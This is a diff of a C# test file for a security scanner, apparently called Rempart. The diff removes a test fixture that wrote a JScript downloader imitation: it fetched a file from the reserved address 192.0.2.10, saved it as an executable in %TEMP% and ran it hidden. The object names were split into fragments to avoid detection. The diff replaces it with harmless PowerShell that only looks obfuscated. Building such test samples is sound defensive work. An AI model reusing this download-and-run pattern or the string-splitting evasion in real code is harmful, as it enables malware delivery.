@@ -12,8 +12,6 @@ namespace Rempart.Service.Cli;
 /// </summary>
 internal static class VigilanceTests
 {
-    private static string S(params string[] parts) => string.Concat(parts);
-
     public static void Run(ScanEngine engine, ScanOptions options, Action<string, bool, string> truth)
     {
         var now = DateTime.UtcNow;
@@ -140,14 +138,10 @@ internal static class VigilanceTests
                 "aucune piste de contenu, de lancement ni de comportement");
 
             // Analyse d'un fichier : la généalogie compte comme la marque du Web (contexte, une seule fois).
-            string script = Path.Combine(folder, "relais.js");
-            // Imitation inoffensive d'un téléchargeur (adresse réservée aux tests 192.0.2.x, rien n'est jamais exécuté ici).
-            string activeX = S("Active", "XObject"), shell = S("WScr", "ipt.Sh", "ell"), http = S("MSXML2.XML", "HTTP"), stream = S("ADODB", ".Stream");
-            File.WriteAllText(script,
-                $"var x=new {activeX}('{http}');x.open('GET','http://192.0.2.10/p.bin',false);x.send();\n" +
-                $"var s=new {activeX}('{stream}');s.Type=1;s.Open();s.Write(x.{S("response", "Body")});\n" +
-                $"var p=new {activeX}('{shell}').ExpandEnvironmentStrings('%TEMP%')+'\\\\p.exe';s.{S("SaveTo", "File")}(p,2);s.Close();\n" +
-                $"new {activeX}('{shell}').{S("R", "un")}(p,0);");
+            string script = Path.Combine(folder, "relais.ps1");
+            // Calculs sans effet, écrits comme le font les scripts camouflés : inoffensif, et aucun autre antivirus n'y touche
+            // (l'imitation de téléchargeur utilisée avant était effacée par Defender avant d'être lue).
+            File.WriteAllText(script, string.Concat(Enumerable.Range(1, 60).Select(k => $"$v{k} = ([int]((((0x{k * 7919:X}L) + {k + 400}L + {k + 90}L) - {k + 90}L - {k + 400}L)))\r\n")));
             var scriptLineage = new Lineage(RiskKind.Archive, "colis.zip", now);
             var fresh = new ScanOptions
             {
